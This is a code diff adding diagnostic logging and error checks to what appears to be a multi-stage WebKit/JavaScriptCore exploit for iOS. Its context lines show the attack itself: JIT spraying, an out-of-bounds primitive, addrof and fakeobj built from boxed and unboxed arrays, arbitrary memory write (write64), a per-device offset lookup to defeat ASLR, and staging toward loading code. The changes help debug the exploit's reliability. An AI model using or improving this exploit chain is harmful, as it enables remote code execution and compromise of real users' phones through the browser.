@@ -8597,10 +8597,12 @@ async function _aarw_main() {
         })()
 
         async function _make_rw(p_rce, mk_stage1, verify = false) {
+            print("[diag] _make_rw: ENTER");
             for (let i = 0; i < 20000; ++i) {
                 _f2i(i);
                 _i2f(i);
             }
+            print("[diag] _make_rw: warmup done");
 
             function getarg() {
                 return arguments;
@@ -8614,6 +8616,7 @@ async function _aarw_main() {
                 let invkr = [i,getarg(i,2,3,4)];
                 get_oob(invkr, 0);
             }
+            print("[diag] _make_rw: JIT spray done");
 
             let arrs = new Array(4000);
             for (let i = 0; i < 4000; ++i) {
@@ -8627,10 +8630,13 @@ async function _aarw_main() {
                 };
                 arrs[i] = obj;
             }
+            print("[diag] _make_rw: arrs allocated");
 
             mk_stage1();
+            print("[diag] _make_rw: mk_stage1 completed");
             // GC is fine now
             if (verify) _dgc(10000);
+            print("[diag] _make_rw: EXIT");
         }
         return {_make_rw};
 
@@ -8819,6 +8825,7 @@ async function _aarw_main() {
         function setup_stage1_prim(p_rce)
         {
           print("inside stage1_prim");
+          print("[diag] setup_stage1_prim: ENTER");
           function addrof(object) {
               return BigInt.fromDouble((p_rce.addrof(object)));
           }
@@ -9304,8 +9311,19 @@ const device_chipset = {
           print(`libsystem_pthread_linkedit: ${libsystem_pthread_linkedit.hex()}`);
           device_model = linkedit_to_device[ios_version][libsystem_pthread_linkedit];
           print("device_model: " + device_model);
+          if (!device_model) {
+              print("[diag] ERROR: device_model is undefined — linkedit_to_device lookup failed");
+              print("[diag] ios_version:", JSON.stringify(ios_version));
+              print("[diag] libsystem_pthread_linkedit:", libsystem_pthread_linkedit.hex());
+              print("[diag] available keys:", Object.keys(linkedit_to_device[ios_version] || {}));
+              throw new Error("device_model undefined for " + libsystem_pthread_linkedit.hex());
+          }
           chipset = device_chipset[device_model];
           offsets = rce_offsets[device_model];
+          if (!offsets) {
+              print("[diag] ERROR: offsets is undefined for device_model:", device_model);
+              throw new Error("offsets undefined for " + device_model);
+          }
           slide = globalFuncParseFloat - offsets.JavaScriptCore__globalFuncParseFloat;
           print(`slide: ${slide.hex()}`);
           for (const key of Object.keys(offsets)) {
@@ -9351,6 +9369,7 @@ const device_chipset = {
         }
         function setup_stage2_prim()
         {
+          print("[diag] setup_stage2_prim: ENTER");
           p.addrof = function addrof(o) {
             boxed_arr[0] = o;
             return BigInt.fromDouble(unboxed_arr[0]);
@@ -9359,6 +9378,7 @@ const device_chipset = {
             unboxed_arr[0] = addr.asDouble();
             return boxed_arr[0];
           }
+          print("[diag] setup_stage2_prim: addrof/fakeobj defined");
           let scribble_element;
           let scribbles = [];
           let prev_addr = 0n;
@@ -9369,21 +9389,28 @@ const device_chipset = {
             };
             if (p.addrof(o) - prev_addr === 0x20n) {
               scribble_element = o;
+              print("[diag] setup_stage2_prim: scribble_element found at i=" + i);
               break;
             }
             scribbles.push(o);
             prev_addr = p.addrof(o);
+          }
+          if (!scribble_element) {
+              print("[diag] ERROR: scribble_element not found after 500 iterations — addrof may be broken");
+              throw new Error("scribble_element not found");
           }
           let change_scribble_holder = {
             p1: p.fakeobj(0x108240700000000n),
             p2: scribble_element
           };
           let change_scribble = p.fakeobj(p.addrof(change_scribble_holder) + 0x10n);
+          print("[diag] setup_stage2_prim: change_scribble created");
           scribble_element.p3 = 1.1;
           scribble_element[0] = 1.1;
           let double_array_cell = BigInt.fromDouble(change_scribble[0]);
           change_scribble_holder.p1 = p.fakeobj(double_array_cell);
           const original_cell = change_scribble[0];
+          print("[diag] setup_stage2_prim: original_cell captured");
           p.write64 = function (addr, value) {
             change_scribble[0] = original_cell;
             change_scribble[1] = (addr + 0x10n).asDouble();
@@ -9440,8 +9467,11 @@ const device_chipset = {
             type: 'prepare_dlopen_workers'
           });
         }
+        print("[diag] _aarw_main: calling setup_stage1_prim");
         setup_stage1_prim(p_rce);
+        print("[diag] _aarw_main: setup_stage1_prim completed, calling setup_stage2_prim");
         setup_stage2_prim();
+        print("[diag] _aarw_main: setup_stage2_prim completed");
     } catch (e) {
         if (e instanceof TryAgainError) {
             print('failed _make_rw ... retry');
